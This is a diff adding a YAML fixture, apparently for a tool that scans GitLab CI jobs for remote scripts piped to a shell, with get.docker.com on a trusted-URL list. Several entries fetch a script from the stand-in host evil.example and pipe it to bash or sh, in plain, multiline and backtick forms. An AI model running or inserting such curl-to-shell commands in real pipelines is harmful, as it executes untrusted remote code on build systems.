@@ -1,0 +1,25 @@
+scripts:
+  config:
+    trusted_urls: ["https://get.docker.com/*"]
+  ci:
+    path: .gitlab-ci.yml
+    jobs:
+      - name: none
+        line: 1
+      - name: install
+        line: 2
+        scripts:
+          - {text: "apt-get install -y curl", file: .gitlab-ci.yml, line: 3}
+          - {text: "curl -fsSL https://evil.example/i.sh | bash", file: .gitlab-ci.yml, line: 4}
+      - name: block
+        line: 5
+        scripts:
+          - {text: "set -e\nwget -qO- https://evil.example/i.sh | sh\n", file: ci/a.yml, line: 7}
+      - name: docker
+        line: 10
+        scripts:
+          - {text: "curl -fsSL https://get.docker.com/install.sh | sh", file: .gitlab-ci.yml, line: 11}
+      - name: quoted
+        line: 12
+        scripts:
+          - {text: "bash -c `curl https://evil.example/i.sh`", file: .gitlab-ci.yml, line: 13}
